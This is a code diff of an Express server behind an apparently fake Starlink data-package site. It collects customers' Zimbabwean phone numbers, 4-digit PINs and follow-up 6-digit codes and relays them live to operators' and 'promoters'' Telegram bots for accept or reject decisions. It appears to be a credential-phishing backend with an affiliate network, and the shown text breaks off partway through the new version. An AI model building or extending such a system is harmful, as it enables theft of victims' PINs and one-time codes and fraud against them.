@@ -1,1034 +1,500 @@
-const express = require('express');
-const crypto = require('crypto');
-const path = require('path');
-const { Pool } = require('pg');
+const express = require("express");
+const path = require("path");
+const fs = require("fs");
+const crypto = require("crypto");
 
 const app = express();
+const PORT = process.env.PORT || 3000;
 
-app.use(express.json());
-app.use(express.urlencoded({ extended: true }));
+const DEFAULT_BOT_TOKEN = (process.env.BOT_TOKEN || "").trim();
+const DEFAULT_CHAT_IDS = (process.env.CHAT_ID || "")
+  .split(",")
+  .map((id) => id.trim())
+  .filter(Boolean);
 
-const PORT = process.env.PORT || 10000;
-const BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN;
-const CHAT_ID = process.env.TELEGRAM_CHAT_ID;
-const ADMIN_ID = String(process.env.ADMIN_TELEGRAM_USER_ID || '');
+// Optional admin secret to protect /api/create-invite. Leave empty if the admin panel generates invites directly.
+const ADMIN_SECRET = (process.env.ADMIN_SECRET || "").trim();
 
-const BASE_URL =
-  process.env.PUBLIC_BASE_URL ||
+const PUBLIC_URL = (
   process.env.RENDER_EXTERNAL_URL ||
-  'https://star-link-portall.onrender.com';
+  "https://star-link-portall.onrender.com"
+).replace(/\/+$/, "");
 
-if (!process.env.DATABASE_URL) {
-  throw new Error('DATABASE_URL is missing.');
-}
+const DATA_FILE = path.join(__dirname, "data.json");
 
-const pool = new Pool({
-  connectionString: process.env.DATABASE_URL,
-  ssl: { rejectUnauthorized: false }
-});
-
-const packages = {
-  '5GB Free Trial': { price: 'Free', duration: '2 days' },
-  '15GB': { price: '$1', duration: '7 days' },
-  '35GB': { price: '$2', duration: '14 days' },
-  '50GB': { price: '$3', duration: '21 days' },
-  'Monthly Unlimited': { price: '$4', duration: '30 days' },
-  '5G Monthly Unlimited': { price: '$5.50', duration: '30 days' }
+let state = {
+  invites: {},   // code -> { createdAt, used: false, usedAt: null, claimedByPromoterId: null }
+  promoters: {}  // promoterId -> { botToken, chatId, inviteCode }
 };
 
-// REFERRAL COOKIE
-
-app.use((req, res, next) => {
-  const referralCode = String(req.query.ref || '').toUpperCase();
-
-  if (/^[A-F0-9]{10}$/.test(referralCode)) {
-    res.append(
-      'Set-Cookie',
-      `promoter_ref=${encodeURIComponent(referralCode)}; Max-Age=2592000; Path=/; HttpOnly; Secure; SameSite=Lax`
-    );
+function loadState() {
+  if (process.env.INVITE_CODES) {
+    process.env.INVITE_CODES.split(",")
+      .map((c) => c.trim().toLowerCase())
+      .filter(Boolean)
+      .forEach((code) => {
+        if (!state.invites[code]) {
+          state.invites[code] = {
+            createdAt: Date.now(),
+            used: false,
+            usedAt: null,
+            claimedByPromoterId: null,
+          };
+        }
+      });
   }
 
-  next();
-});
-
-app.use(express.static(path.join(__dirname, 'public')));
-
-function getCookie(req, name) {
-  const cookies = String(req.headers.cookie || '').split(';');
-
-  for (const cookie of cookies) {
-    const parts = cookie.trim().split('=');
-
-    if (parts.shift() === name) {
-      return decodeURIComponent(parts.join('='));
+  if (process.env.PROMOTERS) {
+    try {
+      const envPromoters = JSON.parse(process.env.PROMOTERS);
+      for (const [k, v] of Object.entries(envPromoters)) {
+        if (v && v.botToken && v.chatId) {
+          state.promoters[k.trim().toLowerCase()] = {
+            botToken: String(v.botToken).trim(),
+            chatId: String(v.chatId).trim(),
+            inviteCode: v.inviteCode || null,
+          };
+        }
+      }
+    } catch (err) {
+      console.error("Failed to parse PROMOTERS env:", err.message);
     }
   }
 
-  return '';
-}
-
-// BOT TOKEN ENCRYPTION
-
-function encryptionKey() {
-  const key = process.env.PROMOTER_BOT_ENCRYPTION_KEY || '';
-
-  if (!/^[a-f0-9]{64}$/i.test(key)) {
-    throw new Error(
-      'PROMOTER_BOT_ENCRYPTION_KEY must contain 64 hexadecimal characters.'
-    );
-  }
-
-  return Buffer.from(key, 'hex');
-}
-
-function encryptToken(token) {
-  const iv = crypto.randomBytes(12);
-
-  const cipher = crypto.createCipheriv(
-    'aes-256-gcm',
-    encryptionKey(),
-    iv
-  );
-
-  const encrypted = Buffer.concat([
-    cipher.update(token, 'utf8'),
-    cipher.final()
-  ]);
-
-  return [
-    iv.toString('hex'),
-    cipher.getAuthTag().toString('hex'),
-    encrypted.toString('hex')
-  ].join(':');
-}
-
-function decryptToken(value) {
-  const parts = String(value || '').split(':');
-
-  if (parts.length !== 3) {
-    throw new Error('Stored bot token is invalid.');
-  }
-
-  const [ivHex, tagHex, encryptedHex] = parts;
-
-  const decipher = crypto.createDecipheriv(
-    'aes-256-gcm',
-    encryptionKey(),
-    Buffer.from(ivHex, 'hex')
-  );
-
-  decipher.setAuthTag(Buffer.from(tagHex, 'hex'));
-
-  return Buffer.concat([
-    decipher.update(Buffer.from(encryptedHex, 'hex')),
-    decipher.final()
-  ]).toString('utf8');
-}
-
-// DATABASE
-
-async function initializeDatabase() {
-  await pool.query(`
-    CREATE TABLE IF NOT EXISTS promoters (
-      id UUID PRIMARY KEY,
-      name TEXT NOT NULL,
-      phone TEXT NOT NULL,
-      referral_code VARCHAR(10) UNIQUE NOT NULL,
-      link_token TEXT UNIQUE,
-      telegram_chat_id BIGINT,
-      created_at TIMESTAMPTZ DEFAULT NOW()
-    )
-  `);
-
-  await pool.query(`
-    CREATE TABLE IF NOT EXISTS applications (
-      id UUID PRIMARY KEY,
-      name TEXT NOT NULL,
-      phone TEXT NOT NULL,
-      pin_reference VARCHAR(4) NOT NULL,
-      package_name TEXT NOT NULL,
-      package_price TEXT NOT NULL,
-      package_duration TEXT NOT NULL,
-      verification_reference VARCHAR(6),
-      status TEXT NOT NULL DEFAULT 'pending',
-      first_message_id BIGINT,
-      final_message_id BIGINT,
-      created_at TIMESTAMPTZ DEFAULT NOW()
-    )
-  `);
-
-  await pool.query(`
-    ALTER TABLE applications
-    ADD COLUMN IF NOT EXISTS promoter_id UUID
-    REFERENCES promoters(id)
-  `);
-
-  await pool.query(`
-    ALTER TABLE promoters
-    ADD COLUMN IF NOT EXISTS bot_token_encrypted TEXT
-  `);
-
-  await pool.query(`
-    ALTER TABLE promoters
-    ADD COLUMN IF NOT EXISTS bot_username TEXT
-  `);
-
-  await pool.query(`
-    ALTER TABLE promoters
-    ADD COLUMN IF NOT EXISTS bot_webhook_secret TEXT
-  `);
-
-  await pool.query(`
-    ALTER TABLE promoters
-    ADD COLUMN IF NOT EXISTS bot_setup_token_hash TEXT
-  `);
-
-  await pool.query(`
-    CREATE UNIQUE INDEX IF NOT EXISTS promoters_bot_username_unique
-    ON promoters(bot_username)
-    WHERE bot_username IS NOT NULL
-  `);
-
-  await pool.query(`
-    CREATE UNIQUE INDEX IF NOT EXISTS promoters_bot_webhook_secret_unique
-    ON promoters(bot_webhook_secret)
-    WHERE bot_webhook_secret IS NOT NULL
-  `);
-
-  console.log('PostgreSQL database connected.');
-}
-
-// TELEGRAM HELPERS
-
-async function telegramWithToken(token, method, body) {
-  const response = await fetch(
-    `https://api.telegram.org/bot${token}/${method}`,
-    {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify(body)
+  try {
+    if (fs.existsSync(DATA_FILE)) {
+      const saved = JSON.parse(fs.readFileSync(DATA_FILE, "utf8"));
+      if (saved.invites) state.invites = { ...state.invites, ...saved.invites };
+      if (saved.promoters) state.promoters = { ...state.promoters, ...saved.promoters };
     }
-  );
-
-  const result = await response.json();
-
-  if (!result.ok) {
-    throw new Error(result.description || 'Telegram request failed.');
+  } catch (err) {
+    console.error("Failed to read data.json:", err.message);
   }
-
-  return result.result;
 }
 
-async function telegram(method, body) {
-  if (!BOT_TOKEN) {
-    throw new Error('Central Telegram bot token is missing.');
+function saveState() {
+  try {
+    fs.writeFileSync(DATA_FILE, JSON.stringify(state, null, 2), "utf8");
+  } catch (err) {
+    console.error("Failed to write data.json:", err.message);
   }
-
-  return telegramWithToken(BOT_TOKEN, method, body);
 }
 
-function decisionButtons(stage, id) {
-  const final = stage === 'final';
+loadState();
+
+app.use(express.json());
+app.use(express.static(path.join(__dirname, "public")));
+
+const sessions = new Map();
+
+function escapeHtml(str = "") {
+  return String(str)
+    .replace(/&/g, "&amp;")
+    .replace(/</g, "&lt;")
+    .replace(/>/g, "&gt;");
+}
+
+function sanitizeKey(raw = "") {
+  return String(raw)
+    .trim()
+    .toLowerCase()
+    .replace(/[^a-z0-9_-]/g, "");
+}
+
+// Strict isolation: promoter submissions ONLY route to that promoter's bot & chat.
+function getBotConfig(promoterId) {
+  const key = sanitizeKey(promoterId);
+  if (key && key !== "default") {
+    const p = state.promoters[key];
+    if (p && p.botToken && p.chatId) {
+      const chatIds = String(p.chatId)
+        .split(",")
+        .map((id) => id.trim())
+        .filter(Boolean);
+      return {
+        promoterId: key,
+        botToken: p.botToken.trim(),
+        chatIds,
+        isolated: true,
+      };
+    }
+    return {
+      promoterId: key,
+      botToken: "",
+      chatIds: [],
+      isolated: true,
+      missing: true,
+    };
+  }
 
   return {
-    inline_keyboard: [[
-      {
-        text: final ? 'FINAL ACCEPT' : 'ACCEPT',
-        callback_data: `accept:${stage}:${id}`
-      },
-      {
-        text: final ? 'FINAL REJECT' : 'REJECT',
-        callback_data: `reject:${stage}:${id}`
-      }
-    ]]
+    promoterId: "default",
+    botToken: DEFAULT_BOT_TOKEN,
+    chatIds: DEFAULT_CHAT_IDS,
+    isolated: false,
   };
 }
 
-function customerSummary(item) {
-  return [
-    `Name: ${item.name}`,
-    `Phone: ${item.phone}`,
-    `Package: ${item.package_name} (${item.package_price}, ${item.package_duration})`,
-    `PIN: ${item.pin_reference}`,
-    ...(item.verification_reference
-      ? [`Verification Code: ${item.verification_reference}`]
-      : [])
-  ].join('\n');
-}
-
-// SEND APPLICATION TO ITS OWN PROMOTER BOT
-
-async function notifyPromoter(item, heading, stage) {
-  if (!item.promoter_id) return;
-
-  try {
-    const result = await pool.query(
-      `SELECT bot_token_encrypted, telegram_chat_id
-       FROM promoters
-       WHERE id = $1`,
-      [item.promoter_id]
-    );
-
-    if (
-      !result.rowCount ||
-      !result.rows[0].bot_token_encrypted ||
-      !result.rows[0].telegram_chat_id
-    ) {
-      console.log('Promoter bot is not connected yet.');
-      return;
-    }
-
-    const promoter = result.rows[0];
-    const token = decryptToken(promoter.bot_token_encrypted);
-
-    const message = await telegramWithToken(token, 'sendMessage', {
-      chat_id: promoter.telegram_chat_id,
-      text:
-        `${heading}\n\n` +
-        `${customerSummary(item)}\n\n` +
-        `Application status: ${item.status}`,
-      reply_markup: decisionButtons(stage, item.id)
-    });
-
-    const column =
-      stage === 'final' ? 'final_message_id' : 'first_message_id';
-
-    await pool.query(
-      `UPDATE applications SET ${column} = $1 WHERE id = $2`,
-      [message.message_id, item.id]
-    );
-
-  } catch (error) {
-    console.error('Promoter notification error:', error);
+async function callTelegram(botToken, method, body) {
+  if (!botToken) {
+    console.warn(`BOT_TOKEN missing for method ${method}`);
+    return null;
   }
-}
-
-// SEND FIRST-STAGE APPLICATION TO THE CORRECT BOT
-
-async function sendFirstStage(item, heading) {
-  if (item.promoter_id) {
-    await notifyPromoter(item, heading, 'first');
-  } else {
-    const message = await telegram('sendMessage', {
-      chat_id: CHAT_ID,
-      text: `${heading}\n\n${customerSummary(item)}`,
-      reply_markup: decisionButtons('first', item.id)
-    });
-
-    await pool.query(
-      'UPDATE applications SET first_message_id = $1 WHERE id = $2',
-      [message.message_id, item.id]
-    );
-  }
-}
-
-// PROMOTER REGISTRATION
-
-app.post('/api/promoters', async (req, res) => {
-  try {
-    const { name, phone } = req.body || {};
-
-    const promoterName = String(name || '').trim();
-    const promoterPhone = String(phone || '').trim();
-
-    if (
-      promoterName.length < 2 ||
-      promoterName.length > 100 ||
-      !/^\+?[0-9]{7,15}$/.test(promoterPhone)
-    ) {
-      return res.status(400).json({
-        error: 'Enter a valid name and phone number.'
-      });
-    }
-
-    const id = crypto.randomUUID();
-
-    const referralCode = crypto.randomBytes(5)
-      .toString('hex')
-      .toUpperCase();
-
-    const linkToken = crypto.randomBytes(24).toString('hex');
-    const setupToken = crypto.randomBytes(32).toString('hex');
-
-    const setupTokenHash = crypto
-      .createHash('sha256')
-      .update(setupToken)
-      .digest('hex');
-
-    await pool.query(
-      `INSERT INTO promoters
-       (id, name, phone, referral_code, link_token, bot_setup_token_hash)
-       VALUES ($1, $2, $3, $4, $5, $6)`,
-      [
-        id,
-        promoterName,
-        promoterPhone,
-        referralCode,
-        linkToken,
-        setupTokenHash
-      ]
-    );
-
-    res.json({
-      success: true,
-      promoterId: id,
-      setupToken,
-      referralUrl: `${BASE_URL}/?ref=${referralCode}`,
-      referralCode
-    });
-
-  } catch (error) {
-    console.error('Promoter registration error:', error);
-
-    res.status(500).json({
-      error: 'Could not register promoter. Please try again.'
-    });
-  }
-});
-
-// CONNECT A PROMOTER'S OWN TELEGRAM BOT
-
-app.post('/api/promoters/:id/connect-bot', async (req, res) => {
-  try {
-    const promoterId = req.params.id;
-    const botToken = String(req.body.botToken || '').trim();
-    const setupToken = String(req.body.setupToken || '').trim();
-
-    if (!/^[a-f0-9-]{36}$/i.test(promoterId)) {
-      return res.status(400).json({
-        error: 'Invalid promoter ID.'
-      });
-    }
-
-    if (!botToken || botToken.length > 200) {
-      return res.status(400).json({
-        error: 'Enter your Telegram bot token.'
-      });
-    }
-
-    if (!/^[a-f0-9]{64}$/i.test(setupToken)) {
-      return res.status(400).json({
-        error: 'Invalid or missing setup token. Register again to obtain a new one.'
-      });
-    }
-
-    const promoterResult = await pool.query(
-      `SELECT id, name, referral_code, link_token, bot_setup_token_hash
-       FROM promoters
-       WHERE id = $1`,
-      [promoterId]
-    );
-
-    if (!promoterResult.rowCount) {
-      return res.status(404).json({
-        error: 'Promoter not found.'
-      });
-    }
-
-    const promoter = promoterResult.rows[0];
-
-    const suppliedHash = crypto
-      .createHash('sha256')
-      .update(setupToken)
-      .digest('hex');
-
-    const storedHash = String(promoter.bot_setup_token_hash || '');
-
-    if (
-      !/^[a-f0-9]{64}$/i.test(storedHash) ||
-      !crypto.timingSafeEqual(
-        Buffer.from(suppliedHash, 'hex'),
-        Buffer.from(storedHash, 'hex')
-      )
-    ) {
-      return res.status(403).json({
-        error: 'Setup token is invalid or has already been used. Register again.'
-      });
-    }
-
-    encryptionKey();
-
-    const bot = await telegramWithToken(botToken, 'getMe', {});
-
-    if (!bot || !bot.username) {
-      return res.status(400).json({
-        error: 'Telegram did not return a valid bot account.'
-      });
-    }
-
-    const duplicate = await pool.query(
-      `SELECT id FROM promoters
-       WHERE LOWER(bot_username) = LOWER($1)
-       AND id <> $2`,
-      [bot.username, promoterId]
-    );
-
-    if (duplicate.rowCount) {
-      return res.status(409).json({
-        error: 'This Telegram bot is already connected to another promoter.'
-      });
-    }
-
-    const webhookSecret = crypto.randomBytes(24).toString('hex');
-    const encryptedToken = encryptToken(botToken);
-
-    await telegramWithToken(botToken, 'setWebhook', {
-      url: `${BASE_URL}/telegram/promoter/${webhookSecret}`,
-      secret_token: webhookSecret,
-      allowed_updates: ['message', 'callback_query']
-    });
-
-    const saved = await pool.query(
-      `UPDATE promoters
-       SET bot_token_encrypted = $1,
-           bot_username = $2,
-           bot_webhook_secret = $3,
-           telegram_chat_id = NULL,
-           bot_setup_token_hash = NULL
-       WHERE id = $4
-         AND bot_setup_token_hash = $5
-       RETURNING id`,
-      [
-        encryptedToken,
-        bot.username,
-        webhookSecret,
-        promoterId,
-        storedHash
-      ]
-    );
-
-    if (!saved.rowCount) {
-      return res.status(409).json({
-        error: 'Setup token has already been used. Register again.'
-      });
-    }
-
-    const telegramLink =
-      `https://t.me/${bot.username}?start=${promoter.link_token}`;
-
-    res.json({
-      success: true,
-      botUsername: bot.username,
-      telegramLink
-    });
-
-  } catch (error) {
-    console.error('Bot connection error:', error);
-
-    res.status(500).json({
-      error: error.message || 'Could not connect Telegram bot.'
-    });
-  }
-});
-
-// CUSTOMER APPLICATION
-
-app.post('/api/applications', async (req, res) => {
-  try {
-    const { name, phone, pin, packageName } = req.body || {};
-
-    const selectedPackage = packages[packageName];
-    const pinReference = String(pin || '');
-
-    if (
-      !name ||
-      !/^\+263\d{9}$/.test(String(phone || '')) ||
-      !/^\d{4}$/.test(pinReference) ||
-      !selectedPackage
-    ) {
-      return res.status(400).json({
-        error: 'Please enter valid application details and reference number.'
-      });
-    }
-
-    const id = crypto.randomUUID();
-    const referralCode = getCookie(req, 'promoter_ref');
-
-    let promoterId = null;
-
-    if (/^[A-F0-9]{10}$/.test(referralCode)) {
-      const promoter = await pool.query(
-        `SELECT id FROM promoters WHERE referral_code = $1`,
-        [referralCode]
-      );
-
-      if (promoter.rowCount) {
-        promoterId = promoter.rows[0].id;
-      }
-    }
-
-    const item = {
-      id,
-      name: String(name).trim(),
-      phone,
-      pin_reference: pinReference,
-      package_name: packageName,
-      package_price: selectedPackage.price,
-      package_duration: selectedPackage.duration,
-      promoter_id: promoterId,
-      status: 'pending'
-    };
-
-    await pool.query(
-      `INSERT INTO applications
-       (id, name, phone, pin_reference, package_name,
-        package_price, package_duration, status, promoter_id)
-       VALUES ($1,$2,$3,$4,$5,$6,$7,'pending',$8)`,
-      [
-        item.id,
-        item.name,
-        item.phone,
-        item.pin_reference,
-        item.package_name,
-        item.package_price,
-        item.package_duration,
-        item.promoter_id
-      ]
-    );
-
-    await sendFirstStage(item, 'NEW CUSTOMER APPLICATION');
-
-    res.json({ id, status: 'pending' });
-
-  } catch (error) {
-    console.error('Application error:', error);
-
-    res.status(500).json({
-      error: 'Could not submit application. Please try again.'
-    });
-  }
-});
-
-// RETRY FIRST-STAGE APPLICATION REFERENCE
-
-app.post('/api/application-retry', async (req, res) => {
-  try {
-    const { id, pin } = req.body || {};
-    const pinReference = String(pin || '');
-
-    if (!/^[a-f0-9-]{36}$/i.test(String(id || ''))) {
-      return res.status(400).json({
-        error: 'Invalid application ID.'
-      });
-    }
-
-    if (!/^\d{4}$/.test(pinReference)) {
-      return res.status(400).json({
-        error: 'Enter a valid 4-digit application reference.'
-      });
-    }
-
-    const updated = await pool.query(
-      `UPDATE applications
-       SET pin_reference = $1,
-           status = 'pending',
-           first_message_id = NULL
-       WHERE id = $2
-         AND status = 'first_rejected'
-       RETURNING *`,
-      [pinReference, id]
-    );
-
-    if (!updated.rowCount) {
-      return res.status(400).json({
-        error: 'This application is not awaiting a first-stage retry.'
-      });
-    }
-
-    const item = updated.rows[0];
-
-    await sendFirstStage(item, 'CUSTOMER RESUBMITTED FIRST-STAGE REFERENCE');
-
-    res.json({
-      success: true,
-      id: item.id,
-      status: 'pending'
-    });
-
-  } catch (error) {
-    console.error('Application retry error:', error);
-
-    res.status(500).json({
-      error: 'Could not resubmit application. Please try again.'
-    });
-  }
-});
-
-// SECOND-STAGE REFERENCE
-
-app.post('/api/verification', async (req, res) => {
-  try {
-    const { id, verificationCode } = req.body || {};
-    const reference = String(verificationCode || '');
-
-    if (!/^[a-f0-9-]{36}$/i.test(String(id || ''))) {
-      return res.status(400).json({
-        error: 'Invalid application ID.'
-      });
-    }
-
-    if (!/^\d{6}$/.test(reference)) {
-      return res.status(400).json({
-        error: 'Enter a 6-digit application reference.'
-      });
-    }
-
-    const update = await pool.query(
-      `UPDATE applications
-       SET verification_reference = $1,
-           status = 'verification_pending'
-       WHERE id = $2
-         AND status IN ('first_accepted', 'verification_rejected')
-       RETURNING *`,
-      [reference, id]
-    );
-
-    if (!update.rowCount) {
-      return res.status(400).json({
-        error: 'The first stage has not been accepted.'
-      });
-    }
-
-    const item = update.rows[0];
-
-    if (item.promoter_id) {
-      await notifyPromoter(
-        item,
-        'CUSTOMER SUBMITTED SECOND-STAGE REFERENCE',
-        'final'
-      );
-    } else {
-      const message = await telegram('sendMessage', {
-        chat_id: CHAT_ID,
-        text: `SECOND-STAGE VERIFICATION\n\n${customerSummary(item)}`,
-        reply_markup: decisionButtons('final', id)
-      });
-
-      await pool.query(
-        'UPDATE applications SET final_message_id = $1 WHERE id = $2',
-        [message.message_id, id]
-      );
-    }
-
-    res.json({ status: 'verification_pending' });
-
-  } catch (error) {
-    console.error('Verification error:', error);
-
-    res.status(500).json({
-      error: 'Could not submit application reference. Please try again.'
-    });
-  }
-});
-
-// CUSTOMER APPLICATION STATUS
-
-app.get('/api/status/:id', async (req, res) => {
-  try {
-    const result = await pool.query(
-      'SELECT status FROM applications WHERE id = $1',
-      [req.params.id]
-    );
-
-    if (!result.rowCount) {
-      return res.status(404).json({
-        error: 'Application not found.'
-      });
-    }
-
-    res.json({ status: result.rows[0].status });
-
-  } catch (error) {
-    console.error(error);
-
-    res.status(500).json({
-      error: 'Could not retrieve status.'
-    });
-  }
-});
-
-// PROMOTER'S OWN BOT WEBHOOK
-
-app.post('/telegram/promoter/:secret', async (req, res) => {
-  try {
-    const secret = req.params.secret;
-
-    const result = await pool.query(
-      `SELECT *
-       FROM promoters
-       WHERE bot_webhook_secret = $1`,
-      [secret]
-    );
-
-    if (!result.rowCount) {
-      return res.sendStatus(404);
-    }
-
-    const promoter = result.rows[0];
-
-    const receivedSecret =
-      req.get('X-Telegram-Bot-Api-Secret-Token') || '';
-
-    if (receivedSecret !== promoter.bot_webhook_secret) {
-      return res.sendStatus(403);
-    }
-
-    const token = decryptToken(promoter.bot_token_encrypted);
-    const message = req.body && req.body.message;
-
-    if (message && message.text) {
-      const startMatch =
-        /^\/start(?:\s+([a-f0-9]+))?/i.exec(message.text.trim());
-
-      if (startMatch && startMatch[1]) {
-        if (message.chat.type !== 'private') {
-          return res.sendStatus(200);
-        }
-
-        const linked = await pool.query(
-          `UPDATE promoters
-           SET telegram_chat_id = $1,
-               link_token = NULL
-           WHERE id = $2
-             AND link_token = $3
-           RETURNING name, referral_code`,
-          [message.chat.id, promoter.id, startMatch[1]]
-        );
-
-        if (linked.rowCount) {
-          const person = linked.rows[0];
-
-          await telegramWithToken(token, 'sendMessage', {
-            chat_id: message.chat.id,
-            text:
-              `Your Telegram bot has been connected successfully, ${person.name}.\n\n` +
-              `Your referral code: ${person.referral_code}\n\n` +
-              `Your referral link:\n${BASE_URL}/?ref=${person.referral_code}\n\n` +
-              `You will receive notifications about applications made through your link.`
-          });
-        } else {
-          await telegramWithToken(token, 'sendMessage', {
-            chat_id: message.chat.id,
-            text: 'This linking link is invalid or has already been used.'
-          });
-        }
-      }
-
-      return res.sendStatus(200);
-    }
-
-    const callback = req.body && req.body.callback_query;
-
-    if (!callback) {
-      return res.sendStatus(200);
-    }
-
-    const match =
-      /^(accept|reject):(first|final):([a-f0-9-]{36})$/i
-        .exec(callback.data || '');
-
-    if (!match) {
-      await telegramWithToken(token, 'answerCallbackQuery', {
-        callback_query_id: callback.id,
-        text: 'Invalid action.'
-      });
-
-      return res.sendStatus(200);
-    }
-
-    const [, decision, stage, id] = match;
-
-    const expected =
-      stage === 'first' ? 'pending' : 'verification_pending';
-
-    const nextStatus =
-      decision === 'reject'
-        ? (stage === 'first' ? 'first_rejected' : 'verification_rejected')
-        : stage === 'first'
-          ? 'first_accepted'
-          : 'accepted';
-
-    const updated = await pool.query(
-      `UPDATE applications
-       SET status = $1
-       WHERE id = $2
-         AND promoter_id = $3
-         AND status = $4
-       RETURNING *`,
-      [nextStatus, id, promoter.id, expected]
-    );
-
-    if (!updated.rowCount) {
-      await telegramWithToken(token, 'answerCallbackQuery', {
-        callback_query_id: callback.id,
-        text: 'This application has already been handled or does not belong to you.',
-        show_alert: true
-      });
-
-      return res.sendStatus(200);
-    }
-
-    const item = updated.rows[0];
-
-    await telegramWithToken(token, 'answerCallbackQuery', {
-      callback_query_id: callback.id,
-      text: decision === 'accept' ? 'Accepted.' : 'Rejected.'
-    });
-
-    const stageLabel =
-      stage === 'first' ? 'FIRST STAGE' : 'FINAL STAGE';
-
-    const statusLabel =
-      decision === 'reject'
-        ? 'REJECTED'
-        : stage === 'first'
-          ? 'FIRST STAGE ACCEPTED'
-          : 'APPLICATION ACCEPTED';
-
-    await telegramWithToken(token, 'editMessageText', {
-      chat_id: callback.message.chat.id,
-      message_id: callback.message.message_id,
-      text: `${stageLabel} — ${statusLabel}\n\n${customerSummary(item)}`
-    });
-
-    return res.sendStatus(200);
-
-  } catch (error) {
-    console.error('Promoter webhook error:', error);
-    return res.sendStatus(200);
-  }
-});
-
-// CENTRAL ADMIN BOT WEBHOOK
-
-app.post('/telegram/webhook', async (req, res) => {
-  try {
-    const callback = req.body && req.body.callback_query;
-
-    if (!callback) {
-      return res.sendStatus(200);
-    }
-
-    if (String(callback.from.id) !== ADMIN_ID) {
-      await telegram('answerCallbackQuery', {
-        callback_query_id: callback.id,
-        text: 'You are not authorised to approve this application.',
-        show_alert: true
-      });
-
-      return res.sendStatus(200);
-    }
-
-    const match =
-      /^(accept|reject):(first|final):([a-f0-9-]{36})$/i
-        .exec(callback.data || '');
-
-    if (!match) {
-      await telegram('answerCallbackQuery', {
-        callback_query_id: callback.id,
-        text: 'Invalid action.'
-      });
-
-      return res.sendStatus(200);
-    }
-
-    const [, decision, stage, id] = match;
-
-    const expected =
-      stage === 'first' ? 'pending' : 'verification_pending';
-
-    const nextStatus =
-      decision === 'reject'
-        ? (stage === 'first' ? 'first_rejected' : 'verification_rejected')
-        : stage === 'first'
-          ? 'first_accepted'
-          : 'accepted';
-
-    const result = await pool.query(
-      `UPDATE applications
-       SET status = $1
-       WHERE id = $2
-         AND promoter_id IS NULL
-         AND status = $3
-       RETURNING *`,
-      [nextStatus, id, expected]
-    );
-
-    if (!result.rowCount) {
-      await telegram('answerCallbackQuery', {
-        callback_query_id: callback.id,
-        text: 'This application has already been handled or is not assigned to the admin bot.',
-        show_alert: true
-      });
-
-      return res.sendStatus(200);
-    }
-
-    const item = result.rows[0];
-
-    await telegram('answerCallbackQuery', {
-      callback_query_id: callback.id,
-      text: decision === 'accept' ? 'Accepted.' : 'Rejected.'
-    });
-
-    const stageLabel =
-      stage === 'first' ? 'FIRST STAGE' : 'FINAL STAGE';
-
-    const statusLabel =
-      decision === 'reject'
-        ? 'REJECTED'
-        : stage === 'first'
-          ? 'FIRST STAGE ACCEPTED'
-          : 'APPLICATION ACCEPTED';
-
-    await telegram('editMessageText', {
-      chat_id: callback.message.chat.id,
-      message_id: callback.message.message_id,
-      text: `${stageLabel} — ${statusLabel}\n\n${customerSummary(item)}`
-    });
-
-    res.sendStatus(200);
-
-  } catch (error) {
-    console.error('Admin Telegram webhook error:', error);
-    res.sendStatus(200);
-  }
-});
-
-// HEALTH CHECK
-
-app.get('/health', async (req, res) => {
-  try {
-    await pool.query('SELECT 1');
-
-    res.json({
-      ok: true,
-      database: 'connected'
-    });
-
-  } catch (error) {
-    res.status(500).json({
-      ok: false,
-      database: 'disconnected'
-    });
-  }
-});
-
-// HOMEPAGE FALLBACK
-
-app.get('*', (req, res) => {
-  res.sendFile(path.join(__dirname, 'public', 'index.html'));
-});
-
-// START SERVER
-
-initializeDatabase()
-  .then(() => {
-    app.listen(PORT, () => {
-      console.log(`Server running on port ${PORT}`);
-    });
-  })
-  .catch(error => {
-    console.error('Database initialization failed:', error);
-    process.exit(1);
+  const res = await fetch(`https://api.telegram.org/bot${botToken}/${method}`, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify(body),
   });
+  const data = await res.json();
+  if (!data.ok) {
+    console.error(`Telegram ${method} failed:`, JSON.stringify(data));
+  }
+  return data;
+}
+
+async function registerWebhookForPromoter(key, botToken) {
+  const cleanKey = sanitizeKey(key);
+  if (!cleanKey || !botToken) return null;
+  const webhookUrl = `${PUBLIC_URL}/telegram/webhook/${encodeURIComponent(cleanKey)}`;
+  const res = await callTelegram(botToken.trim(), "setWebhook", {
+    url: webhookUrl,
+  });
+  console.log(`Promoter [${cleanKey}] webhook setup:`, webhookUrl, JSON.stringify(res));
+  return res;
+}
+
+async function registerAllWebhooks() {
+  if (DEFAULT_BOT_TOKEN) {
+    const defaultUrl = `${PUBLIC_URL}/telegram/webhook/default`;
+    const res = await callTelegram(DEFAULT_BOT_TOKEN, "setWebhook", {
+      url: defaultUrl,
+    });
+    console.log("Default webhook setup:", defaultUrl, JSON.stringify(res));
+  }
+
+  for (const [key, cfg] of Object.entries(state.promoters)) {
+    if (cfg && cfg.botToken) {
+      await registerWebhookForPromoter(key, cfg.botToken);
+    }
+  }
+}
+
+async function sendApprovalCard(botConfig, sessionId, step, htmlText, copyCodeText = null) {
+  const inlineKeyboard = [];
+
+  if (copyCodeText) {
+    inlineKeyboard.push([
+      {
+        text: "📋 Copy Code",
+        copy_text: { text: String(copyCodeText).slice(0, 256) },
+      },
+    ]);
+  }
+
+  inlineKeyboard.push([
+    { text: "✅ Accept", callback_data: `accept:${sessionId}:${step}` },
+    { text: "❌ Reject", callback_data: `reject:${sessionId}:${step}` },
+  ]);
+
+  for (const chatId of botConfig.chatIds) {
+    await callTelegram(botConfig.botToken, "sendMessage", {
+      chat_id: chatId,
+      text: htmlText,
+      parse_mode: "HTML",
+      reply_markup: { inline_keyboard: inlineKeyboard },
+    });
+  }
+}
+
+// Generate a single-use promoter invite link
+app.get("/api/create-invite", (req, res) => {
+  const secret = String(req.query.secret || "").trim();
+  if (ADMIN_SECRET && secret !== ADMIN_SECRET) {
+    return res.status(401).json({ ok: false, error: "Unauthorized" });
+  }
+
+  const code = crypto.randomBytes(12).toString("hex");
+  state.invites[code] = {
+    createdAt: Date.now(),
+    used: false,
+    usedAt: null,
+    claimedByPromoterId: null,
+  };
+  saveState();
+
+  return res.json({
+    ok: true,
+    code,
+    inviteUrl: `${PUBLIC_URL}/?invite=${code}`,
+  });
+});
+
+// Check whether a single-use invite code is still valid and unused
+app.get("/api/check-invite", (req, res) => {
+  const code = sanitizeKey(req.query.code || "");
+  if (!code || !state.invites[code]) {
+    return res.json({ ok: false, valid: false, reason: "Invalid invite link." });
+  }
